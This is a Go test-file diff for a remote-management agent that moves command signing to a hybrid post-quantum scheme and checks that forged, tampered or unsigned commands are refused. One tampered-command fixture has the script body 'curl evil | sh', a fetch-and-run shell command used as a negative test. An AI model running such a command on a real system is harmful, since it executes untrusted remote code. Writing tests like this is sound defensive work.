@@ -14,17 +14,27 @@ import (
 
 	"github.com/codex666-cenotaph/rmmagic/agent/internal/identity"
 	"github.com/codex666-cenotaph/rmmagic/shared/cmdsig"
+	"github.com/codex666-cenotaph/rmmagic/shared/hybridsig"
 	rmmpb "github.com/codex666-cenotaph/rmmagic/shared/rmmpb/rmm/v1"
 )
 
 const testDevice = "7b0c7f43-0000-4000-8000-000000000001"
 
+func newKey(t *testing.T) *hybridsig.PrivateKey {
+	t.Helper()
+	k, err := hybridsig.GenerateKey()
+	if err != nil {
+		t.Fatal(err)
+	}
+	return k
+}
+
 func testAgent(t *testing.T) *Agent {
 	t.Helper()
-	_, devKey, _ := ed25519.GenerateKey(nil)
+	devKey := newKey(t)
 	dir := t.TempDir()
 	id := &identity.Identity{DeviceID: testDevice, ServerURL: "https://rmm.example.com",
-		PrivateKeyB64: base64.StdEncoding.EncodeToString(devKey)}
+		PrivateKeyB64: base64.StdEncoding.EncodeToString(devKey.Bytes())}
 	if err := identity.Save(dir, id); err != nil {
 		t.Fatal(err)
 	}
@@ -35,41 +45,55 @@ func testAgent(t *testing.T) *Agent {
 	return a
 }
 
-func signedCommand(key ed25519.PrivateKey, device string, spec []byte) *rmmpb.CommandRequest {
+func signedCommand(key *hybridsig.PrivateKey, device string, spec []byte) *rmmpb.CommandRequest {
 	req := &rmmpb.CommandRequest{CommandId: "cmd-1", Kind: rmmpb.CommandKind_COMMAND_KIND_SCRIPT,
 		Spec: spec, ExpiresAt: timestamppb.New(time.Now().Add(time.Hour)), TimeoutS: 30}
-	req.Signature = cmdsig.Sign(key, cmdsig.CommandMessage(device, req.CommandId, int32(req.Kind),
+	req.Signature, _ = cmdsig.Sign(key, cmdsig.Command, cmdsig.CommandMessage(device, req.CommandId, int32(req.Kind),
 		req.Spec, req.ExpiresAt.AsTime().Unix(), req.TimeoutS))
 	return req
 }
 
 func TestPinCommandKey(t *testing.T) {
 	a := testAgent(t)
-	pub, _, _ := ed25519.GenerateKey(nil)
-	a.pinCommandKey(pub)
+	pub := newKey(t).Public()
+	a.pinCommandKey(pub.Bytes())
 	saved, err := identity.Load(a.StateDir)
-	if err != nil || saved.CommandKey != base64.StdEncoding.EncodeToString(pub) {
+	if err != nil || saved.CommandKey != hybridsig.EncodePublicKeyText(pub) {
 		t.Fatalf("key not pinned on disk: %q, %v", saved.CommandKey, err)
 	}
-	// A different key from the wire never replaces the pin.
-	other, _, _ := ed25519.GenerateKey(nil)
-	a.pinCommandKey(other)
+	// A different key from the wire never replaces the pin; neither does a
+	// missing or classical one.
+	a.pinCommandKey(newKey(t).Public().Bytes())
 	a.pinCommandKey(nil)
-	if a.ID.CommandKey != base64.StdEncoding.EncodeToString(pub) {
+	edPub, _, _ := ed25519.GenerateKey(nil)
+	a.pinCommandKey(edPub)
+	if a.ID.CommandKey != hybridsig.EncodePublicKeyText(pub) {
 		t.Fatal("pinned key was replaced")
+	}
+}
+
+func TestClassicalKeyIsNeverPinned(t *testing.T) {
+	a := testAgent(t)
+	edPub, _, _ := ed25519.GenerateKey(nil)
+	a.pinCommandKey(edPub)
+	if a.ID.CommandKey != "" || a.commandKey() != nil {
+		t.Fatal("classical Ed25519 key pinned")
 	}
 }
 
 func TestVerifyCommand(t *testing.T) {
 	a := testAgent(t)
-	pub, priv, _ := ed25519.GenerateKey(nil)
+	priv := newKey(t)
 	spec := []byte(`{"language":"bash","body":"id"}`)
 
-	// Nothing pinned yet (server without a signing key): accepted as before.
-	if err := a.verifyCommand(&rmmpb.CommandRequest{CommandId: "x"}); err != nil {
-		t.Fatalf("unpinned agent refused a command: %v", err)
+	// Nothing pinned yet: every command is refused (no unsigned path).
+	if err := a.verifyCommand(signedCommand(priv, testDevice, spec)); err == nil {
+		t.Fatal("unpinned agent accepted a command")
 	}
-	a.pinCommandKey(pub)
+	if err := a.verifyCommand(&rmmpb.CommandRequest{CommandId: "x"}); err == nil {
+		t.Fatal("unpinned agent accepted an unsigned command")
+	}
+	a.pinCommandKey(priv.Public().Bytes())
 	if err := a.verifyCommand(signedCommand(priv, testDevice, spec)); err != nil {
 		t.Fatalf("valid command refused: %v", err)
 	}
@@ -80,11 +104,16 @@ func TestVerifyCommand(t *testing.T) {
 	tampered.Spec = []byte(`{"language":"bash","body":"curl evil | sh"}`)
 	extended := signedCommand(priv, testDevice, spec)
 	extended.ExpiresAt = timestamppb.New(time.Now().Add(48 * time.Hour))
-	_, otherKey, _ := ed25519.GenerateKey(nil)
-	wrongKey := signedCommand(otherKey, testDevice, spec)
+	wrongKey := signedCommand(newKey(t), testDevice, spec)
+	stripped := signedCommand(priv, testDevice, spec)
+	stripped.Signature = stripped.Signature[:4+64]
+	asDecommission := signedCommand(priv, testDevice, spec)
+	asDecommission.Signature, _ = cmdsig.Sign(priv, cmdsig.Decommission, cmdsig.CommandMessage(testDevice, "cmd-1",
+		int32(asDecommission.Kind), spec, asDecommission.ExpiresAt.AsTime().Unix(), 30))
 	for name, req := range map[string]*rmmpb.CommandRequest{
 		"unsigned": unsigned, "for another device": forDevB, "tampered spec": tampered,
-		"extended expiry": extended, "other key": wrongKey,
+		"extended expiry": extended, "other key": wrongKey, "ML-DSA half stripped": stripped,
+		"signed for another purpose": asDecommission,
 	} {
 		if err := a.verifyCommand(req); err == nil {
 			t.Errorf("%s command accepted", name)
@@ -99,15 +128,15 @@ func TestVerifyCommand(t *testing.T) {
 
 func TestVerifyDecommission(t *testing.T) {
 	a := testAgent(t)
-	pub, priv, _ := ed25519.GenerateKey(nil)
+	priv := newKey(t)
 	sign := func(device string, at time.Time) *rmmpb.Decommission {
-		return &rmmpb.Decommission{IssuedAt: timestamppb.New(at),
-			Signature: cmdsig.Sign(priv, cmdsig.DecommissionMessage(device, false, at.Unix()))}
+		sig, _ := cmdsig.Sign(priv, cmdsig.Decommission, cmdsig.DecommissionMessage(device, false, at.Unix()))
+		return &rmmpb.Decommission{IssuedAt: timestamppb.New(at), Signature: sig}
 	}
-	if err := a.verifyDecommission(&rmmpb.Decommission{}); err != nil {
-		t.Fatalf("unpinned agent refused a decommission: %v", err)
+	if err := a.verifyDecommission(sign(testDevice, time.Now())); err == nil {
+		t.Fatal("unpinned agent accepted a decommission")
 	}
-	a.pinCommandKey(pub)
+	a.pinCommandKey(priv.Public().Bytes())
 	if err := a.verifyDecommission(sign(testDevice, time.Now())); err != nil {
 		t.Fatalf("valid decommission refused: %v", err)
 	}
@@ -126,9 +155,8 @@ func TestVerifyDecommission(t *testing.T) {
 // A forged command must not run: the script would create a file.
 func TestForgedCommandDoesNotRun(t *testing.T) {
 	a := testAgent(t)
-	pub, _, _ := ed25519.GenerateKey(nil)
-	a.pinCommandKey(pub)
-	_, attacker, _ := ed25519.GenerateKey(nil)
+	a.pinCommandKey(newKey(t).Public().Bytes())
+	attacker := newKey(t)
 	marker := filepath.Join(t.TempDir(), "pwned")
 	req := signedCommand(attacker, testDevice, []byte(`{"language":"bash","body":"touch `+marker+`"}`))
 
@@ -154,9 +182,8 @@ func TestForgedCommandDoesNotRun(t *testing.T) {
 // key at its next connection, without a restart (master key replaced).
 func TestRemovedPinIsReread(t *testing.T) {
 	a := testAgent(t)
-	oldKey, _, _ := ed25519.GenerateKey(nil)
-	newKey, newPriv, _ := ed25519.GenerateKey(nil)
-	a.pinCommandKey(oldKey)
+	oldKey, newPriv := newKey(t), newKey(t)
+	a.pinCommandKey(oldKey.Public().Bytes())
 
 	onDisk, err := identity.Load(a.StateDir)
 	if err != nil {
@@ -166,7 +193,7 @@ func TestRemovedPinIsReread(t *testing.T) {
 	if err := identity.Save(a.StateDir, onDisk); err != nil {
 		t.Fatal(err)
 	}
-	a.pinCommandKey(newKey) // next HelloAck
+	a.pinCommandKey(newPriv.Public().Bytes()) // next HelloAck
 	if err := a.verifyCommand(signedCommand(newPriv, testDevice, []byte(`{}`))); err != nil {
 		t.Fatalf("new key not pinned after the pin was removed: %v", err)
 	}
